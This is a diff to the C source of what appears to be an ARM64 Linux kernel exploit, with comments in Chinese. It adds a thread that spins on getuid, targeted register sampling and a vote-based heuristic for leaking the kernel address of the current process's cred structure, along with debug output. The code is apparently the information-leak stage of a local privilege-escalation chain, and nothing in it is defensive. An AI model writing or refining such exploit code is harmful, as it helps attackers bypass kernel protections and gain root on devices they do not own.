@@ -568,6 +568,10 @@ static int collect_cs(struct prec *out, int max, long it)
 }
 
 static int collect(struct prec *out, int max, int mode);   /* fwd for leak_cred_x8 */
+/* ★A569 前置声明：getuid 自旋线程 + 定向采样 */
+static volatile int g_gu_stop, g_gu_tid;
+static void *gu_thread(void *a);
+static int collect_tid(pid_t tid, struct prec *out, int max, int dur_ms);
 static uint64_t leak_cred_x8(void)   /* ★A406: 从 getuid 路径的 x8 采样里捞 real cred 地址 */
 {
     enum { N = 120000 };
@@ -1162,7 +1166,15 @@ static int leak_current_v4(void)
     uint64_t hi = lo + 0x8;       /* 只取这一个采样点 */
 
     if (!rs) return 0;
-    n = collect(rs, N, 4);        /* mode 4 = getuid loop */
+    /* ★A570: gu_thread 采样改为可选；默认走原 collect（保持与 p69 一致的栈几何） */
+    if (getenv("G12_GU_SAMPLE")) {
+      pthread_t _th; g_gu_stop = 0; g_gu_tid = 0;
+      if (pthread_create(&_th, 0, gu_thread, 0) == 0) {
+          int _w; for (_w = 0; _w < 200 && !g_gu_tid; _w++) usleep(1000);
+          n = collect_tid((pid_t)g_gu_tid, rs, N, 3000);   /* ★A571: 拉长采样窗 */
+          g_gu_stop = 1; pthread_join(_th, 0);
+      } else n = collect(rs, N, 4);
+    } else n = collect(rs, N, 4);        /* mode 4 = getuid loop */
     for (i = 0; i < n; i++) {
         uint64_t off = rs[i].ip - g_text, v;
         {   /* 2162: 两个实测可信采样点：0x1a72580 与 0x28498c（都是 current） */
@@ -1323,6 +1335,23 @@ static int leak_current_v3(void)
 
 /* __arm64_sys_getuid loads current->cred into x8 (mrs sp_el0 / ldr x8,[x8,#0x7e8]);
  * a sample on the two instructions that follow still carries that pointer in x8. */
+static void *gu_thread(void *a)
+{
+    (void)a;
+    g_gu_tid = (int)tid_of();
+    __sync_synchronize();
+    { unsigned int _x = 0x9e3779b9u;
+      while (!g_gu_stop) {
+          volatile int _junk = 0; int _k, _i;
+          _x = _x * 1103515245u + 12345u;
+          _k = (int)((_x >> 16) & 0x3f);      /* ★A571: 0..63 次空转打散采样相位 */
+          for (_i = 0; _i < _k; _i++) _junk += _i;
+          (void)_junk;
+          (void)syscall(SYS_getuid);
+      } }
+    return 0;
+}
+
 static uint64_t leak_cred(void)
 {
     enum { N = 120000, NW = 6 };
@@ -1354,6 +1383,33 @@ static uint64_t leak_cred(void)
         cnt[k]++;
         if (cnt[k] > best) { best = cnt[k]; bv = vals[k]; }
     }
+    /* ★A570: 窗口法失效时的启发式回退 —— 在采样里挑最频繁的"physmap、64 对齐、非页对齐"x8 指针。
+     * 依据：getuid 路径 ldr x8,[x8,#2040] 之后 x8 就是 cred，命中频率远高于其它零散指针。 */
+    if (!bv && getenv("G12_CRED_HEUR")) {
+        uint64_t hv[64]; int hc[64]; int hn = 0, j, bestv = 0, bestc = 0; uint64_t bvv = 0;
+        for (j = 0; j < n; j++) {
+            uint64_t v = rs[j].x8; int k2;
+            if ((v >> 40) != 0xffffffULL) continue;
+            if ((v >> 32) == 0xffffff80ULL) continue;
+            if (v & 0x3f) continue;
+            if ((v & 0xfff) == 0) continue;
+            if (v < 0xffffffc000000000ULL || v > 0xffffffc300000000ULL) continue;
+            for (k2 = 0; k2 < hn; k2++) if (hv[k2] == v) break;
+            if (k2 == hn) { if (hn >= 64) continue; hv[hn] = v; hc[hn] = 0; hn++; }
+            hc[k2]++;
+            if (hc[k2] > bestc) { bestc = hc[k2]; bvv = hv[k2]; }
+        }
+        { char _h[160]; int _t = snprintf(_h, sizeof _h, "heur n=%d nv=%d best=%#llx votes=%d", n, hn,
+                                          (unsigned long long)bvv, bestc);
+          for (j = 0; j < hn && j < 3; j++)
+              _t += snprintf(_h + _t, sizeof _h - _t, " c%d=%#llx x%d", j, (unsigned long long)hv[j], hc[j]);
+          mark(_h); }
+        if (bestc >= 20) bv = bvv;   /* 票数门槛：低于 20 视为噪声 */
+    }
+    { int _q; for (_q = 0; _q < 8 && _q < n; _q++)
+        printf("[cred-dbg] ip=%#llx off=%#llx x8=%#llx x0=%#llx\n",
+               (unsigned long long)rs[_q].ip, (unsigned long long)(rs[_q].ip - g_text),
+               (unsigned long long)rs[_q].x8, (unsigned long long)rs[_q].x0); }
     free(rs);
     printf("[cred] n=%d hits=%d best=%d cred=0x%llx\n",
            n, hits, best, (unsigned long long)bv);
